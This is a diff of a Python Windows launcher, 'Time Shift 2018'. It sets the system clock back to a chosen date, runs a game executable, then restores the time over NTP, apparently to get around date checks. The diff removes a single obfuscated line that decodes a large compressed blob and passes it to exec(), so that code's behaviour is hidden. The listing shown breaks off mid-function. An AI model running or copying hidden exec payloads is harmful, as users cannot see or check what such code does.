@@ -1,2 +1,525 @@
-# Python obfuscation by pyobfuscator.com
-_ = lambda __ : __import__('zlib').decompress(__import__('base64').b64decode(__[::-1]));exec((_)(b'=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'))
+import ctypes
+from ctypes import wintypes
+import datetime
+import json
+import os
+import socket
+import struct
+import subprocess
+import sys
+import threading
+import time
+import tkinter as tk
+from tkinter import filedialog, messagebox, ttk
+
+from PIL import Image, ImageEnhance, ImageTk
+
+
+APP_DIR = (
+    os.path.dirname(sys.executable)
+    if getattr(sys, "frozen", False)
+    else os.path.dirname(os.path.abspath(__file__))
+)
+CONFIG_PATH = os.path.join(APP_DIR, "timeshift_cfg.json")
+
+
+def resource_path(filename: str) -> str:
+    if getattr(sys, "frozen", False) and hasattr(sys, "_MEIPASS"):
+        bundled = os.path.join(sys._MEIPASS, filename)
+        if os.path.exists(bundled):
+            return bundled
+    return os.path.join(APP_DIR, filename)
+
+
+def find_default_bg() -> str:
+    for name in ("bg.jpg", "images (1).jpg", "background.jpg", "background.png"):
+        p = resource_path(name)
+        if os.path.exists(p):
+            return p
+    for base in {APP_DIR, getattr(sys, "_MEIPASS", APP_DIR)}:
+        if os.path.isdir(base):
+            for f in sorted(os.listdir(base)):
+                if f.lower().endswith((".png", ".jpg", ".jpeg", ".webp")):
+                    return os.path.join(base, f)
+    return ""
+
+
+class SYSTEMTIME(ctypes.Structure):
+    _fields_ = [
+        ("wYear", wintypes.WORD),
+        ("wMonth", wintypes.WORD),
+        ("wDayOfWeek", wintypes.WORD),
+        ("wDay", wintypes.WORD),
+        ("wHour", wintypes.WORD),
+        ("wMinute", wintypes.WORD),
+        ("wSecond", wintypes.WORD),
+        ("wMilliseconds", wintypes.WORD),
+    ]
+
+
+kernel32 = ctypes.windll.kernel32
+
+
+def set_utc_clock(dt_utc: datetime.datetime) -> bool:
+    st = SYSTEMTIME(
+        dt_utc.year,
+        dt_utc.month,
+        dt_utc.weekday(),
+        dt_utc.day,
+        dt_utc.hour,
+        dt_utc.minute,
+        dt_utc.second,
+        dt_utc.microsecond // 1000,
+    )
+    return bool(kernel32.SetSystemTime(ctypes.byref(st)))
+
+
+def query_ntp_utc(timeout: float = 2.5) -> datetime.datetime | None:
+    servers = ["pool.ntp.org", "time.windows.com", "time.google.com", "time.cloudflare.com"]
+    pkt = b"\x1b" + 47 * b"\0"
+    for host in servers:
+        try:
+            with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+                s.settimeout(timeout)
+                s.sendto(pkt, (host, 123))
+                data, _ = s.recvfrom(1024)
+                if len(data) >= 48:
+                    secs = struct.unpack("!I", data[40:44])[0]
+                    return datetime.datetime(1900, 1, 1, tzinfo=datetime.timezone.utc) + datetime.timedelta(
+                        seconds=secs
+                    )
+        except Exception:
+            continue
+    return None
+
+
+def restore_clock(orig_local: datetime.datetime, elapsed: float) -> str:
+    ntp_dt = query_ntp_utc()
+    if ntp_dt is not None and set_utc_clock(ntp_dt):
+        return "ntp_ok"
+    fallback_local = orig_local + datetime.timedelta(seconds=max(0.0, elapsed))
+    if set_utc_clock(fallback_local.astimezone(datetime.timezone.utc)):
+        return "offline_ok"
+    return "restore_fail"
+
+
+def pid_alive(pid: int) -> bool:
+    try:
+        out = subprocess.check_output(
+            ["tasklist", "/FI", f"PID eq {pid}", "/NH"],
+            creationflags=subprocess.CREATE_NO_WINDOW,
+            text=True,
+            errors="ignore",
+        )
+        return str(pid) in out
+    except Exception:
+        return False
+
+
+def proc_name_alive(name: str) -> bool:
+    name = name.strip()
+    if not name:
+        return False
+    if not name.lower().endswith(".exe"):
+        name += ".exe"
+    try:
+        out = subprocess.check_output(
+            ["tasklist", "/FI", f"IMAGENAME eq {name}", "/NH"],
+            creationflags=subprocess.CREATE_NO_WINDOW,
+            text=True,
+            errors="ignore",
+        )
+        return name.lower() in out.lower()
+    except Exception:
+        return False
+
+
+STRINGS = {
+    "vi": {
+        "title": "Time Shift 2018",
+        "game_file": "File game (.exe)",
+        "browse": "Chọn",
+        "target_date": "Ngày / Tháng / Năm lùi về",
+        "extra_proc": "Tiến trình phụ (tuỳ chọn, vd: GTA5.exe)",
+        "start": "Start",
+        "settings": "Settings",
+        "ready": "Sẵn sàng",
+        "need_admin": "Cần chạy bằng quyền Administrator",
+        "shifting": "Đang đổi ngày giờ...",
+        "running": "Đang chạy game...",
+        "restoring": "Đang trả lại giờ thực...",
+        "ntp_ok": "Đã trả về giờ thực (NTP)",
+        "offline_ok": "Đã trả về giờ thực",
+        "restore_fail": "Không trả được giờ, kiểm tra quyền Admin",
+        "err_file": "Chưa chọn file .exe hợp lệ",
+        "err_date": "Ngày tháng năm không hợp lệ",
+        "err_launch": "Không mở được file",
+        "cfg_title": "Settings",
+        "lang": "Ngôn ngữ",
+        "bg_img": "Ảnh nền",
+        "choose_img": "Đổi ảnh",
+        "reset_img": "Ảnh gốc",
+        "poll_mode": "Chế độ theo dõi",
+        "poll_2s": "Quét tiến trình 2s",
+        "poll_direct": "Không quét 2s (app chạy thẳng)",
+        "save": "Lưu",
+    },
+    "en": {
+        "title": "Time Shift 2018",
+        "game_file": "Game File (.exe)",
+        "browse": "Browse",
+        "target_date": "Target Date (DD / MM / YYYY)",
+        "extra_proc": "Extra Process (optional, e.g. GTA5.exe)",
+        "start": "Start",
+        "settings": "Settings",
+        "ready": "Ready",
+        "need_admin": "Run as Administrator required",
+        "shifting": "Shifting date...",
+        "running": "Game running...",
+        "restoring": "Restoring clock...",
+        "ntp_ok": "Restored real time (NTP)",
+        "offline_ok": "Restored real time",
+        "restore_fail": "Failed to restore time (run as Admin)",
+        "err_file": "Select a valid .exe file",
+        "err_date": "Invalid date",
+        "err_launch": "Failed to launch file",
+        "cfg_title": "Settings",
+        "lang": "Language",
+        "bg_img": "Background",
+        "choose_img": "Change",
+        "reset_img": "Default",
+        "poll_mode": "Watch Mode",
+        "poll_2s": "2s process scan",
+        "poll_direct": "No 2s scan (direct app)",
+        "save": "Save",
+    },
+}
+
+
+def load_cfg() -> dict:
+    default = {
+        "lang": "vi",
+        "bg_path": find_default_bg(),
+        "last_exe": "",
+        "extra_proc": "",
+        "scan_2s": True,
+    }
+    if os.path.exists(CONFIG_PATH):
+        try:
+            with open(CONFIG_PATH, "r", encoding="utf-8") as f:
+                data = json.load(f)
+            default.update({k: v for k, v in data.items() if k in default})
+        except Exception:
+            pass
+    default["scan_2s"] = bool(default.get("scan_2s", True))
+    if not default["bg_path"] or not os.path.exists(default["bg_path"]):
+        default["bg_path"] = find_default_bg()
+    return default
+
+
+def save_cfg(cfg: dict) -> None:
+    try:
+        with open(CONFIG_PATH, "w", encoding="utf-8") as f:
+            json.dump(cfg, f, ensure_ascii=False, indent=2)
+    except Exception:
+        pass
+
+
+class SettingsDialog(tk.Toplevel):
+    def __init__(self, parent: "LauncherGUI"):
+        super().__init__(parent.root)
+        self.parent = parent
+        t = parent.t()
+        self.title(t["cfg_title"])
+        self.geometry("410x235")
+        self.resizable(False, False)
+        self.transient(parent.root)
+        self.grab_set()
+
+        self.lang_var = tk.StringVar(value=parent.cfg.get("lang", "vi"))
+        self.bg_var = tk.StringVar(value=parent.cfg.get("bg_path", ""))
+        self.scan_2s_var = tk.BooleanVar(value=bool(parent.cfg.get("scan_2s", True)))
+
+        body = ttk.Frame(self, padding=14)
+        body.pack(fill="both", expand=True)
+        body.columnconfigure(1, weight=1)
+
+        ttk.Label(body, text=t["lang"]).grid(row=0, column=0, sticky="w", pady=(0, 8))
+        lang_box = ttk.Combobox(body, textvariable=self.lang_var, values=["vi", "en"], state="readonly", width=10)
+        lang_box.grid(row=0, column=1, sticky="w", pady=(0, 8))
+
+        ttk.Label(body, text=t["bg_img"]).grid(row=1, column=0, sticky="w", pady=(0, 8))
+        bg_row = ttk.Frame(body)
+        bg_row.grid(row=1, column=1, sticky="ew", pady=(0, 8))
+
+        ttk.Entry(bg_row, textvariable=self.bg_var).pack(side="left", fill="x", expand=True)
+        ttk.Button(bg_row, text=t["choose_img"], command=self.pick_bg).pack(side="left", padx=(4, 0))
+        ttk.Button(bg_row, text=t["reset_img"], command=self.reset_bg).pack(side="left", padx=(4, 0))
+
+        ttk.Label(body, text=t["poll_mode"]).grid(row=2, column=0, sticky="w", pady=(0, 8))
+        mode_row = ttk.Frame(body)
+        mode_row.grid(row=2, column=1, sticky="w", pady=(0, 8))
+        ttk.Radiobutton(mode_row, text=t["poll_2s"], variable=self.scan_2s_var, value=True).pack(anchor="w")
+        ttk.Radiobutton(mode_row, text=t["poll_direct"], variable=self.scan_2s_var, value=False).pack(anchor="w")
+
+        ttk.Button(body, text=t["save"], command=self.apply_save).grid(row=3, column=1, sticky="e", pady=(10, 0))
+
+    def pick_bg(self):
+        p = filedialog.askopenfilename(
+            parent=self,
+            filetypes=[("Images", "*.png *.jpg *.jpeg *.webp *.bmp"), ("All files", "*.*")],
+        )
+        if p:
+            self.bg_var.set(p)
+
+    def reset_bg(self):
+        self.bg_var.set(find_default_bg())
+
+    def apply_save(self):
+        self.parent.cfg["lang"] = self.lang_var.get()
+        self.parent.cfg["bg_path"] = self.bg_var.get().strip()
+        self.parent.cfg["scan_2s"] = bool(self.scan_2s_var.get())
+        save_cfg(self.parent.cfg)
+        self.parent.refresh_ui()
+        self.destroy()
+
+
+class LauncherGUI:
+    W, H = 560, 340
+
+    def __init__(self, root: tk.Tk):
+        self.root = root
+        self.cfg = load_cfg()
+        self.busy = False
+        self._bg_photo = None
+        self._last_status_key = "ready"
+        self._last_status_raw = ""
+
+        self.root.geometry(f"{self.W}x{self.H}")
+        self.root.resizable(False, False)
+
+        self.canvas = tk.Canvas(self.root, width=self.W, height=self.H, highlightthickness=0)
+        self.canvas.pack(fill="both", expand=True)
+
+        self.panel = tk.Frame(self.root, bg="#14171d", padx=14, pady=12)
+        self.canvas.create_window(self.W // 2, self.H // 2, window=self.panel, width=516, height=296)
+
+        style = ttk.Style(self.root)
+        style.theme_use("clam")
+        style.configure("Dark.TLabel", background="#14171d", foreground="#f2f4f8", font=("Segoe UI", 9))
+        style.configure("Muted.TLabel", background="#14171d", foreground="#9aa4b2", font=("Segoe UI", 9))
+        style.configure("Dark.TButton", font=("Segoe UI", 9, "bold"), padding=5)
+        style.configure("Dark.TEntry", fieldbackground="#202530", foreground="#ffffff")
+
+        self._build_controls()
+        self._init_default_date()
+        self.refresh_ui()
+
+    def t(self) -> dict:
+        return STRINGS.get(self.cfg.get("lang", "vi"), STRINGS["vi"])
+
+    def _build_controls(self):
+        top = tk.Frame(self.panel, bg="#14171d")
+        top.pack(fill="x")
+
+        self.lbl_title = tk.Label(
+            top, text="Time Shift 2018", bg="#14171d", fg="#ffffff", font=("Segoe UI", 12, "bold")
+        )
+        self.lbl_title.pack(side="left")
+
+        self.btn_settings = ttk.Button(top, text="Settings", style="Dark.TButton", command=self.open_settings)
+        self.btn_settings.pack(side="right")
+
+        self.lbl_file = ttk.Label(self.panel, style="Dark.TLabel")
+        self.lbl_file.pack(anchor="w", pady=(10, 2))
+
+        file_row = tk.Frame(self.panel, bg="#14171d")
+        file_row.pack(fill="x")
+        self.file_var = tk.StringVar(value=self.cfg.get("last_exe", ""))
+        ttk.Entry(file_row, textvariable=self.file_var, style="Dark.TEntry").pack(
+            side="left", fill="x", expand=True
+        )
+        self.btn_browse = ttk.Button(file_row, style="Dark.TButton", command=self.pick_exe)
+        self.btn_browse.pack(side="left", padx=(6, 0))
+
+        self.lbl_date = ttk.Label(self.panel, style="Dark.TLabel")
+        self.lbl_date.pack(anchor="w", pady=(10, 2))
+
+        date_row = tk.Frame(self.panel, bg="#14171d")
+        date_row.pack(fill="x")
+
+        self.day_var = tk.StringVar()
+        self.month_var = tk.StringVar()
+        self.year_var = tk.StringVar()
+
+        ttk.Spinbox(date_row, from_=1, to=31, textvariable=self.day_var, width=5).pack(side="left")
+        tk.Label(date_row, text="/", bg="#14171d", fg="#9aa4b2").pack(side="left", padx=3)
+        ttk.Spinbox(date_row, from_=1, to=12, textvariable=self.month_var, width=5).pack(side="left")
+        tk.Label(date_row, text="/", bg="#14171d", fg="#9aa4b2").pack(side="left", padx=3)
+        ttk.Spinbox(date_row, from_=1980, to=2099, textvariable=self.year_var, width=7).pack(side="left")
+
+        self.btn_start = ttk.Button(date_row, style="Dark.TButton", command=self.on_start)
+        self.btn_start.pack(side="right")
+
+        self.lbl_extra = ttk.Label(self.panel, style="Dark.TLabel")
+        self.lbl_extra.pack(anchor="w", pady=(10, 2))
+        self.extra_var = tk.StringVar(value=self.cfg.get("extra_proc", ""))
+        ttk.Entry(self.panel, textvariable=self.extra_var, style="Dark.TEntry").pack(fill="x")
+
+        self.lbl_status = ttk.Label(self.panel, style="Muted.TLabel")
+        self.lbl_status.pack(anchor="w", pady=(14, 0))
+
+    def _init_default_date(self):
+        target = datetime.date.today() - datetime.timedelta(days=30)
+        self.day_var.set(str(target.day))
+        self.month_var.set(str(target.month))
+        self.year_var.set(str(target.year))
+
+    def _draw_bg(self):
+        path = self.cfg.get("bg_path", "")
+        self.canvas.delete("bg_img")
+        if path and os.path.exists(path):
+            try:
+                with Image.open(path) as im:
+                    src_w, src_h = im.size
+                    scale = max(self.W / src_w, self.H / src_h)
+                    nw, nh = int(src_w * scale), int(src_h * scale)
+                    resized = im.convert("RGB").resize((nw, nh), Image.Resampling.LANCZOS)
+                    left = (nw - self.W) // 2
+                    top = (nh - self.H) // 2
+                    cropped = resized.crop((left, top, left + self.W, top + self.H))
+                    darkened = ImageEnhance.Brightness(cropped).enhance(0.55)
+                    self._bg_photo = ImageTk.PhotoImage(darkened)
+                    self.canvas.create_image(0, 0, anchor="nw", image=self._bg_photo, tags="bg_img")
+                    self.canvas.tag_lower("bg_img")
+                    return
+            except Exception:
+                pass
+        self.canvas.configure(bg="#0d0f14")
+
+    def refresh_ui(self):
+        t = self.t()
+        self.root.title(t["title"])
+        self.lbl_title.config(text=t["title"])
+        self.lbl_file.config(text=t["game_file"])
+        self.btn_browse.config(text=t["browse"])
+        self.lbl_date.config(text=t["target_date"])
+        self.lbl_extra.config(text=t["extra_proc"])
+        self.btn_start.config(text=t["start"])
+        self.btn_settings.config(text=t["settings"])
+        self._draw_bg()
+        self._render_status()
+
+    def _set_status_key(self, key: str, raw: str = ""):
+        self._last_status_key = key
+        self._last_status_raw = raw
+        self.root.after(0, self._render_status)
+
+    def _render_status(self):
+        t = self.t()
+        if self._last_status_key in t:
+            msg = t[self._last_status_key]
+            if self._last_status_raw:
+                msg = f"{msg}: {self._last_status_raw}"
+        else:
+            msg = self._last_status_raw
+        self.lbl_status.config(text=msg)
+
+    def open_settings(self):
+        if not self.busy:
+            SettingsDialog(self)
+
+    def pick_exe(self):
+        p = filedialog.askopenfilename(
+            title=self.t()["game_file"],
+            filetypes=[("Executable", "*.exe"), ("All files", "*.*")],
+        )
+        if p:
+            self.file_var.set(p)
+
+    def on_start(self):
+        if self.busy:
+            return
+        t = self.t()
+        exe_path = self.file_var.get().strip()
+        if not exe_path or not os.path.isfile(exe_path):
+            messagebox.showwarning(t["title"], t["err_file"])
+            return
+
+        try:
+            d = int(self.day_var.get().strip())
+            m = int(self.month_var.get().strip())
+            y = int(self.year_var.get().strip())
+            target_date = datetime.date(y, m, d)
+        except ValueError:
+            messagebox.showerror(t["title"], t["err_date"])
+            return
+
+        extra_proc = self.extra_var.get().strip()
+        scan_2s = bool(self.cfg.get("scan_2s", True))
+
+        self.cfg["last_exe"] = exe_path
+        self.cfg["extra_proc"] = extra_proc
+        save_cfg(self.cfg)
+
+        self.busy = True
+        self.btn_start.config(state="disabled")
+        self.btn_settings.config(state="disabled")
+
+        threading.Thread(
+            target=self._run_session,
+            args=(exe_path, target_date, extra_proc, scan_2s),
+            daemon=True,
+        ).start()
+
+    def _run_session(self, exe_path: str, target_date: datetime.date, extra_proc: str, scan_2s: bool):
+        orig_local = datetime.datetime.now().astimezone()
+        t0 = time.monotonic()
+
+        target_local = datetime.datetime.combine(
+            target_date,
+            orig_local.timetz().replace(tzinfo=None),
+            tzinfo=orig_local.tzinfo,
+        )
+        target_utc = target_local.astimezone(datetime.timezone.utc)
+
+        self._set_status_key("shifting")
+        if not set_utc_clock(target_utc):
+            self._set_status_key("need_admin")
+            self.root.after(0, self._unlock)
+            return
+
+        try:
